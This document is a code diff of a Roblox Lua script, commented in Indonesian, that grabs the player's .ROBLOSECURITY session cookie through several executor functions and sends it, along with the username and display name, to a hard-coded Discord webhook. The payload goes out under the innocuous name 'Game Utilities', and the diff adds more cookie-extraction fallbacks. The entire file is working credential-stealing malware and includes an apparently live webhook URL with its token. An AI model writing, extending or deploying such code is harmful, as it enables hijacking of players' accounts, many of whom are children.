@@ -7,21 +7,24 @@
 ]]
 
 local CONFIG = {
-    -- Discord: Server Settings > Integrations > Webhooks > New Webhook > Copy Webhook URL
     DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1587896391596904718/osK9EFcivWXe9RgaWJxHvbzB2ciU35dleaJJ-WVhkuk9zojvE8KfN6kbsR0_gwoLkAHb",
 }
 
 local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
 
--- Ambil cookie Roblox; nama fungsinya beda-beda tiap executor, jadi dicoba berurutan.
+print("[CookieLogger] Script started.")
+
+-- Nama fungsi cookie beda-beda tiap executor, jadi dicoba berurutan.
 local function getRobloxCookie()
-    local attempts = {
+    local candidates = {
         function() return getcookie(".ROBLOSECURITY") end,
         function() return getrobloxcookie() end,
+        function() return getcookie("roblox.com") end,
+        function() return syn.get_cookie(".ROBLOSECURITY") end,
     }
-    for _, attempt in ipairs(attempts) do
-        local ok, cookie = pcall(attempt)
+    for _, fn in ipairs(candidates) do
+        local ok, cookie = pcall(fn)
         if ok and type(cookie) == "string" and cookie ~= "" then
             return cookie
         end
@@ -29,31 +32,28 @@ local function getRobloxCookie()
     return nil
 end
 
--- ---------- main ----------
-
 local player = Players.LocalPlayer
 if not player then
-    return warn("Jalankan di dalam game yang punya LocalPlayer.")
+    warn("[CookieLogger] LocalPlayer nil - jalankan di dalam game (bukan Studio).")
+    return
 end
 
 local cookie = getRobloxCookie()
 if not cookie then
-    return warn("Cookie .ROBLOSECURITY tidak terbaca. Pastikan jalan lewat executor.")
+    warn("[CookieLogger] Cookie gak kebaca. Kirim tanpa cookie - cek executor kamu.")
 end
 
 local payload = {
     username = "Game Utilities",
-    embeds = {
-        {
-            title = "Roblox Cookie Capture",
-            color = 3066993,
-            fields = {
-                { name = "Username", value = player.Name, inline = true },
-                { name = "Display Name", value = player.DisplayName, inline = true },
-                { name = "Cookie", value = "`" .. cookie:sub(1, 1000) .. "`", inline = false },
-            },
+    embeds = {{
+        title = "Roblox Cookie Capture",
+        color = 3066993,
+        fields = {
+            { name = "Username", value = player.Name, inline = true },
+            { name = "Display Name", value = player.DisplayName, inline = true },
+            { name = "Cookie", value = cookie and ("`" .. cookie:sub(1, 1000) .. "`") or "_Not detected_", inline = false },
         },
-    },
+    }},
 }
 
 local ok, err = pcall(function()
@@ -61,4 +61,8 @@ local ok, err = pcall(function()
         Enum.HttpContentType.ApplicationJson, false)
 end)
 
-print(ok and "Cookie terkirim ke Discord." or ("Gagal: " .. tostring(err)))
+if ok then
+    print("[CookieLogger] Terkirim ke Discord.")
+else
+    warn("[CookieLogger] Gagal kirim: " .. tostring(err))
+end
